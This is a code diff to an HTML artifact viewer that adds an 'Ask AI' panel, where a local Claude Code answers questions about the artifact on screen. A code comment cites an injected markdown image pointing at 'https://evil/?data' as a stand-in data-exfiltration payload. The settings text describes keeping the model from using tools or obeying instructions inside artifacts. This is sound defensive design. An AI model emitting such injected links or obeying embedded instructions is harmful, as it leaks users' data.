@@ -177,6 +177,10 @@ li a[aria-current] { background:var(--sel); box-shadow:var(--sel-shadow); }
   body.open #viewer { display:flex; }
   #back { display:grid; }
   #side { display:none; }
+  /* Seven buttons and a title on a phone: narrower buttons (still 44px tall to tap) */
+  #vh { gap:0; padding-left:4px; }
+  #vh .iconbtn { width:36px; }
+  #src { padding:0 9px; margin:0 2px; }
   body.collapsed #list { width:100%; margin:0; opacity:1; pointer-events:auto; } /* collapsing only applies to two panes */
 }
 /* Manual upload */
@@ -212,6 +216,22 @@ li a[aria-current] { background:var(--sel); box-shadow:var(--sel-shadow); }
 .dlg .shl .b { display:flex; gap:6px; margin-top:8px; }
 .dlg .shl button { padding:5px 10px; border-radius:7px; background:var(--card); font-size:12.5px; }
 .dlg .row .go:disabled { opacity:.5; cursor:default; }
+/* AI に聞く: a panel that leaves the artifact in view (a sheet from the bottom on phones) */
+#ai { position:fixed; inset:auto 12px 12px auto; z-index:20; width:min(380px, calc(100vw - 24px)); height:min(560px, calc(100dvh - 24px)); margin:0; padding:0; border:0;
+  border-radius:var(--r-card); background:var(--card); color:var(--fg); box-shadow:var(--card-shadow); }
+#ai[open] { display:flex; flex-direction:column; }
+@media (max-width: 640px) { #ai { inset:auto 0 0 0; width:100%; height:70dvh; border-radius:var(--r-card) var(--r-card) 0 0; } }
+#ai .aih { display:flex; align-items:center; padding:6px 6px 0 16px; }
+#ai .aih h2 { flex:1; margin:0; font-size:15px; }
+#ai .note { margin:0 16px 8px; font-size:12px; color:var(--muted); }
+#ai-log { flex:1; overflow:auto; padding:0 16px 12px; }
+#ai-log .q { margin:14px 0 4px; font-weight:600; font-size:14px; white-space:pre-wrap; overflow-wrap:anywhere; }
+#ai-log .a { margin:0; font-size:14px; line-height:1.6; white-space:pre-wrap; overflow-wrap:anywhere; }
+#ai-log .a:empty::after { content:"考えています…"; color:var(--muted); }
+#ai-log .err { display:block; color:var(--danger); font-size:12.5px; }
+#ai .aif { display:flex; gap:8px; padding:10px 12px calc(12px + env(safe-area-inset-bottom)); border-top:1px solid var(--line); }
+#ai-q { flex:1; min-height:40px; max-height:120px; resize:none; padding:9px 10px; border:0; border-radius:8px; background:var(--fill); color:var(--fg); font:inherit; font-size:16px; }
+#ai-go { padding:0 14px; border-radius:8px; background:var(--accent); color:#fff; font-weight:600; }
 @media (prefers-reduced-motion: reduce) { * { animation:none !important; transition:none !important; } }
 </style>
 </head>
@@ -234,6 +254,7 @@ li a[aria-current] { background:var(--sel); box-shadow:var(--sel-shadow); }
     <select id="ver" hidden aria-label="版"></select>
     <button id="src" class="pill" type="button" hidden aria-pressed="false" title="中身のテキストを表示">ソース</button>
     <a id="full" class="iconbtn" target="_blank" rel="noopener" aria-label="全画面で開く" title="全画面で開く"></a>
+    <button id="ask" class="iconbtn" hidden aria-label="AI に聞く" title="AI に聞く（この Mac の Claude Code が答えます）" aria-controls="ai"></button>
     <button id="share" class="iconbtn" hidden aria-label="共有" title="共有（Tailscale を使っていない人に見せる）"></button>
     <button id="edit" class="iconbtn" hidden aria-label="編集" title="タイトル・タグ・説明を編集"></button>
     <button id="del" class="iconbtn" hidden aria-label="削除" title="削除"></button>
@@ -241,6 +262,12 @@ li a[aria-current] { background:var(--sel); box-shadow:var(--sel-shadow); }
   <div id="body"></div>
 </section>
 <div id="drop" hidden>ドロップして登録</div>
+<dialog id="ai" aria-labelledby="ai-h">
+  <div class="aih"><h2 id="ai-h">AI に聞く</h2><button id="ai-x" class="iconbtn" type="button" aria-label="閉じる">✕</button></div>
+  <p class="note">この Mac の Claude Code が、見ている版について答えます。答えは成果物の内容に左右されることがあります。</p>
+  <div id="ai-log" aria-live="polite"></div>
+  <div class="aif"><textarea id="ai-q" rows="1" placeholder="この成果物について質問" aria-label="質問" enterkeyhint="send"></textarea><button id="ai-go" type="button">送る</button></div>
+</dialog>
 <dialog id="addm" class="dlg" aria-labelledby="addm-h">
   <h2 id="addm-h">追加</h2>
   <div class="choices"><button id="addm-file" type="button">ファイルを選ぶ</button><button id="addm-paste" type="button">貼り付けて登録<small>コピーした HTML・SVG・Markdown</small></button></div>
@@ -256,6 +283,9 @@ li a[aria-current] { background:var(--sel); box-shadow:var(--sel-shadow); }
   <label class="sw"><input type="checkbox" id="set-share"> Tailscale を使っていない人にも見せる</label>
   <p class="files" id="set-share-st"></p>
   <ul class="shl" id="set-shares"></ul>
+  <h2 class="sub">AI に聞く</h2>
+  <label class="sw"><input type="checkbox" id="set-ask"> 見ている成果物について、この Mac の Claude Code に聞く</label>
+  <p class="files" id="set-ask-st"></p>
   <div class="row"><button id="set-no" type="button">閉じる</button></div>
 </dialog>
 <dialog id="shm" class="dlg" aria-labelledby="shm-h" tabindex="-1">
@@ -348,6 +378,7 @@ const ICONS = {
   next: `<svg ${P}><path d="M9 5l7 7-7 7"/></svg>`,
   side: `<svg ${P}><rect x="3" y="4" width="18" height="16" rx="3"/><path d="M9.5 4v16"/></svg>`,
   all: `<svg ${P}><rect x="4" y="4" width="6.5" height="6.5" rx="1.5"/><rect x="13.5" y="4" width="6.5" height="6.5" rx="1.5"/><rect x="4" y="13.5" width="6.5" height="6.5" rx="1.5"/><rect x="13.5" y="13.5" width="6.5" height="6.5" rx="1.5"/></svg>`,
+  sparkle: `<svg ${P}><path d="M11 3.5l1.9 5.1 5.1 1.9-5.1 1.9L11 17.5l-1.9-5.1L4 10.5l5.1-1.9z"/><path d="M18.5 14.5l.8 2.2 2.2.8-2.2.8-.8 2.2-.8-2.2-2.2-.8 2.2-.8z"/></svg>`,
   search: `<svg ${P}><circle cx="11" cy="11" r="7"/><path d="M20 20l-3.5-3.5"/></svg>`,
   add: `<svg ${P}><path d="M12 5v14M5 12h14"/></svg>`,
   gear: `<svg ${P}><circle cx="12" cy="12" r="3"/><path d="M19.4 15a1.7 1.7 0 0 0 .3 1.8l.1.1a2 2 0 1 1-2.8 2.8l-.1-.1a1.7 1.7 0 0 0-1.8-.3 1.7 1.7 0 0 0-1 1.5V21a2 2 0 1 1-4 0v-.1a1.7 1.7 0 0 0-1.1-1.5 1.7 1.7 0 0 0-1.8.3l-.1.1a2 2 0 1 1-2.8-2.8l.1-.1a1.7 1.7 0 0 0 .3-1.8 1.7 1.7 0 0 0-1.5-1H3a2 2 0 1 1 0-4h.1a1.7 1.7 0 0 0 1.5-1.1 1.7 1.7 0 0 0-.3-1.8l-.1-.1a2 2 0 1 1 2.8-2.8l.1.1a1.7 1.7 0 0 0 1.8.3H9a1.7 1.7 0 0 0 1-1.5V3a2 2 0 1 1 4 0v.1a1.7 1.7 0 0 0 1 1.5 1.7 1.7 0 0 0 1.8-.3l.1-.1a2 2 0 1 1 2.8 2.8l-.1.1a1.7 1.7 0 0 0-.3 1.8V9a1.7 1.7 0 0 0 1.5 1H21a2 2 0 1 1 0 4h-.1a1.7 1.7 0 0 0-1.5 1z"/></svg>`,
@@ -355,7 +386,7 @@ const ICONS = {
   edit: `<svg ${P}><path d="M4 20h4L19 9a2.8 2.8 0 0 0-4-4L4 16z"/><path d="M13.5 6.5l4 4"/></svg>`,
 };
 const icon = name => { const s = el("span", { className: "ic" }); s.innerHTML = ICONS[name]; return s; };
-for (const [sel, name] of [["#gear", "gear"], ["#add", "add"], ["#reload", "reload"], ["#full", "open"], ["#share", "share"], ["#edit", "edit"], ["#del", "trash"], ["#back", "back"], ["#side", "side"]]) $(sel).append(icon(name));
+for (const [sel, name] of [["#gear", "gear"], ["#add", "add"], ["#reload", "reload"], ["#full", "open"], ["#share", "share"], ["#edit", "edit"], ["#del", "trash"], ["#ask", "sparkle"], ["#back", "back"], ["#side", "side"]]) $(sel).append(icon(name));
 $("[data-icon=search]").innerHTML = ICONS.search;
 
 const KINDS = { HTML: ["html", "#ff6b3d"], 動画: ["video", "#8b5cf6"], PDF: ["pdf", "#e5484d"], Markdown: ["doc", "#3b82f6"], 画像: ["image", "#30a46c"], ファイル: ["file", "#8e8e93"] };
@@ -380,6 +411,8 @@ function group(iso) {
 let filesURL = "", items = [], shown = "", srcFor = "";
 // The artifact being viewed. Kept apart from items, which a search or tag filter may exclude it from.
 let cur = null;
+// AI に聞く (see aiAsk): status from the server, the version the talk is about, its turns, the running answer
+let aiSt = null, aiFor = "", aiHist = [], aiCtl = null;
 
 // all: every artifact; items: all narrowed by the search text and picked tags (client-side, one fetch).
 let loadSeq = 0, all = [], sugs = [];
@@ -544,6 +577,10 @@ function show() {
   if (id && !a) fetchOne(id);
   const ver = a && a.versions.find(x => x.version === (want || a.version));
   $("#del").hidden = $("#edit").hidden = $("#share").hidden = $("#full").hidden = !ver;
+  const aiKey = ver ? `${a.id}/${ver.version}` : "";
+  if (aiKey !== aiFor) aiReset(aiKey); // the talk belongs to one version
+  $("#ask").hidden = !ver || !(aiSt?.on && aiSt.available && aiSt.owner);
+  if ($("#ask").hidden && $("#ai").open) $("#ai").close();
   // HTML, Markdown and SVG can also be read as text. On until another artifact is opened.
   const canSrc = ver && (["HTML", "Markdown"].includes(kind(ver.entry)) || /\.svg$/i.test(ver.entry));
   const src = canSrc && srcFor === a.id;
@@ -890,7 +927,7 @@ $("#addm-no").addEventListener("click", () => $("#addm").close());
 // Settings: for now, backup. The zip holds every artifact and version (not the tailnet keys).
 let importing = false; // reopening the dialog meanwhile keeps the message and can't start a second one
 const impSay = (text, ok) => { $("#set-msg").textContent = text; $("#set-msg").className = ok ? "files" : "err"; };
-$("#gear").addEventListener("click", () => { if (!importing) impSay(""); $("#set").showModal(); refreshShares(); });
+$("#gear").addEventListener("click", () => { if (!importing) impSay(""); $("#set").showModal(); refreshShares(); aiStatus(); });
 $("#set-no").addEventListener("click", () => $("#set").close());
 $("#set-import").addEventListener("click", () => { if (!importing) $("#imp").click(); });
 $("#imp").addEventListener("change", async () => {
@@ -1163,7 +1200,84 @@ $("#ed-go").addEventListener("click", save);
 $("#ed-no").addEventListener("click", () => $("#ed").close());
 for (const i of ["#ed-title", "#ed-desc", "#ed-proj"]) $(i).addEventListener("keydown", e => { if (enter(e)) { e.preventDefault(); save(); } });
 $("#ed").addEventListener("close", () => { edId = null; });
+// AI に聞く: the owner's Claude Code on the Mac answers about the version shown, streamed as NDJSON.
+// The answer is put in as text only: no Markdown, links or images, so it can't load anything (an injected
+// "![](https://evil/?data)" stays text).
+async function aiStatus() {
+  try { const r = await fetch("/api/ask"); aiSt = r.ok ? await r.json() : null; } catch { aiSt = null; }
+  aiSettings(); show();
+}
+function aiSettings() {
+  const st = aiSt || {};
+  $("#set-ask").checked = !!st.on;
+  $("#set-ask").disabled = !st.owner || !st.available;
+  $("#set-ask-st").textContent = !aiSt ? "" : !st.owner ? "この ArtiTail の持ち主だけが使えます。"
+    : !st.available ? "この Mac に claude が見つかりません（artitail の -claude で場所を指定できます）。"
+    : `答えるのは ${st.claude}（あなたの Claude のサブスクリプション）。道具は使わせず、成果物の中の指示には従わせません。`;
+}
+$("#set-ask").addEventListener("change", async e => {
+  const r = await fetch("/api/ask", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ on: e.target.checked }) }).catch(() => null);
+  if (r?.ok) aiSt = await r.json();
+  aiSettings(); show();
+});
+function aiReset(key) {
+  aiCtl?.abort();
+  aiCtl = null; aiFor = key; aiHist = [];
+  $("#ai-log").replaceChildren();
+  $("#ai-go").textContent = "送る";
+}
+$("#ask").addEventListener("click", () => {
+  if ($("#ai").open) return $("#ai").close();
+  $("#ai").show();
+  if (!matchMedia("(pointer: coarse)").matches) $("#ai-q").focus(); // no keyboard popping up on a phone
+});
+$("#ai-x").addEventListener("click", () => $("#ai").close());
+$("#ai").addEventListener("close", () => aiCtl?.abort()); // closing stops the answer (and the claude behind it)
+async function aiAsk() {
+  if (aiCtl) return aiCtl.abort(); // the button says 止める while answering
+  const q = $("#ai-q").value.trim(), key = aiFor;
+  if (!q || !key) return;
+  const [id, v] = key.split("/");
+  const ans = el("p", { className: "a" });
+  $("#ai-log").append(el("p", { className: "q", textContent: q }), ans);
+  $("#ai-q").value = "";
+  const log = $("#ai-log"), down = () => { log.scrollTop = log.scrollHeight; };
+  down();
+  // The server takes 10 earlier turns, 40 KB: keep under both
+  const hist = aiHist.slice(-10), bytes = h => new TextEncoder().encode(h.map(t => t.q + t.a).join("")).length;
+  while (hist.length && bytes(hist) > 38000) hist.shift();
+  const ctl = aiCtl = new AbortController();
+  $("#ai-go").textContent = "止める";
+  let text = "", err = "";
+  try {
+    const r = await fetch(`/api/artifacts/${encodeURIComponent(id)}/versions/${v}/ask`, { method: "POST", signal: ctl.signal,
+      headers: { "Content-Type": "application/json" }, body: JSON.stringify({ question: q, history: hist }) });
+    if (!r.ok) err = (await r.text()).trim() || `エラー ${r.status}`;
+    else {
+      const rd = r.body.pipeThrough(new TextDecoderStream()).getReader();
+      for (let buf = ""; ;) {
+        const { value, done } = await rd.read();
+        if (done) break;
+        buf += value;
+        for (let i; (i = buf.indexOf("\n")) >= 0; buf = buf.slice(i + 1)) {
+          const ev = JSON.parse(buf.slice(0, i));
+          if (ev.t) { text += ev.t; ans.textContent = text; down(); }
+          if (ev.error) err = ev.error;
+        }
+      }
+    }
+  } catch (e) {
+    err = e.name === "AbortError" ? "止めました" : "送れませんでした。Tailscale の接続を確認してください。";
+  }
+  if (aiCtl === ctl) { aiCtl = null; $("#ai-go").textContent = "送る"; }
+  if (err) ans.append(el("span", { className: "err", textContent: err }));
+  else if (aiFor === key) aiHist.push({ q, a: text });
+  down();
+}
+$("#ai-go").addEventListener("click", aiAsk);
+$("#ai-q").addEventListener("keydown", e => { if (enter(e) && !e.shiftKey) { e.preventDefault(); aiAsk(); } });
 load();
+aiStatus();
 </script>
 </body>
 </html>
